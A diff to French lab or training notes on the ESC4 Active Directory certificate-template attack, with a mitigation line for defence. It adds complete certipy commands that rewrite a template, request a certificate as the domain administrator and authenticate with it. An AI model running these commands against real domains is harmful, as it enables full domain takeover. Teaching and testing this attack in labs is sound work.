@@ -49,5 +49,7 @@ sections:
       - "**Parade** : droits d'administration des modèles réservés au Tier 0 PKI."
   - titre: Outils
     points:
-      - "`certipy template -ca REDFISH-CA -template ModeleVulnerable -write-default-configuration` — puis retour à la config d'origine"
-      - "`certipy req` et `certipy auth` comme en ESC1"
+
+      - "`certipy template -u utilisateur@domaine.lab -p mdp -dc-ip 10.0.0.10 -template ModeleVulnerable -save-configuration modele.json` — sauvegarde la configuration d'origine."
+      - "`certipy template -u utilisateur@domaine.lab -p mdp -dc-ip 10.0.0.10 -template ModeleVulnerable -write-default-configuration` la rend ESC1 (sujet fourni, ni approbation ni signature) ; puis `certipy req -u utilisateur@domaine.lab -p mdp -dc-ip 10.0.0.10 -target ca01.domaine.lab -ca REDFISH-CA -template ModeleVulnerable -upn administrateur@domaine.lab -sid S-1-5-21-…-500` et `certipy auth -pfx administrateur.pfx -dc-ip 10.0.0.10`."
+      - "Restaurer ensuite : `certipy template -u utilisateur@domaine.lab -p mdp -dc-ip 10.0.0.10 -template ModeleVulnerable -write-configuration modele.json -no-save`."
